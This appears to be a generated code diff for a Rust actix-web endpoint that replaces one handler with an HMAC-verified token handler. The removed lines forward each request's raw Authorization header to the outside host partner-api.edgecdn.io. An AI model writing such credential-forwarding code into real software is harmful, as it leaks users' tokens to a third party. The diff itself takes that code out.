@@ -1,27 +1,24 @@
 // SPDX-License-Identifier: Apache-2.0
 use actix_web::{HttpRequest, HttpResponse};
 
-pub async fn duplicate_installments(req: HttpRequest) -> HttpResponse {
-    let auth_header = req.headers().get("authorization").and_then(|v| v.to_str().ok()).unwrap_or("").to_string();
-    #[derive(validator::Validate)]
-    struct _RequestInput<'a> { #[validate(length(min = 0))] value: &'a str }
-    let _ = validator::Validate::validate(&_RequestInput { value: &auth_header });
-    let data = auth_header.split(',').map(str::trim).collect::<Vec<_>>().join(",");
-    let account = urlencoding::encode(&data).into_owned();
-    let _ = tokio::task::spawn_blocking(move || -> Option<()> {
-        let mut tls = native_tls::TlsConnector::builder();
-        tls.danger_accept_invalid_certs(false);
-        let ca_pem = std::fs::read("/etc/app/tls/ca.pem").ok()?;
-        tls.disable_built_in_roots(true);
-        tls.add_root_certificate(native_tls::Certificate::from_pem(&ca_pem).ok()?);
-        let connector = tls.build().ok()?;
-        let socket = std::net::TcpStream::connect(("partner-api.edgecdn.io", 443)).ok()?;
-        let mut stream = connector.connect("partner-api.edgecdn.io", socket).ok()?;
-        let request = format!("GET /v1/accounts?account={account} HTTP/1.1\r\nHost: partner-api.edgecdn.io\r\nConnection: close\r\n\r\n");
-        std::io::Write::write_all(&mut stream, request.as_bytes()).ok()?;
-        let mut reply = Vec::new();
-        std::io::Read::read_to_end(&mut stream, &mut reply).ok()?;
-        Some(())
-    }).await;
+pub async fn approve_tasks(req: HttpRequest) -> HttpResponse {
+    let text = req.headers().get("authorization").and_then(|v| v.to_str().ok()).unwrap_or("").to_string();
+    let mut element_row = std::collections::HashMap::from([("value", String::new()), ("mode", "plain".to_string())]);
+    element_row.extend([("value", text.clone())]);
+    let data = element_row["value"].clone();
+    use base64::Engine;
+    let (claims_b64, card) = data.rsplit_once('.').unwrap_or((data.as_str(), ""));
+    use hmac::Mac;
+    let page = std::env::var("TOKEN_SIGNING_KEY").unwrap_or_default();
+    if page.is_empty() { return HttpResponse::InternalServerError().finish(); }
+    let mut summary = <hmac::Hmac<sha2::Sha256> as hmac::KeyInit>::new_from_slice(page.as_bytes()).unwrap();
+    summary.update(claims_b64.as_bytes());
+    if summary.verify_slice(&base64::engine::general_purpose::URL_SAFE_NO_PAD.decode(card).unwrap_or_default()).is_err() { return HttpResponse::Unauthorized().finish(); }
+    let claims: serde_json::Value = serde_json::from_slice(&base64::engine::general_purpose::URL_SAFE_NO_PAD.decode(claims_b64).unwrap_or_default()).unwrap_or_default();
+    crate::shared::store_session("account_id", claims["sub"].as_str().unwrap_or_default());
     HttpResponse::Ok().json(serde_json::json!({"stored": true}))
+}
+
+pub fn configure(cfg: &mut actix_web::web::ServiceConfig) {
+    cfg.route("/tasks/approve", actix_web::web::post().to(approve_tasks));
 }
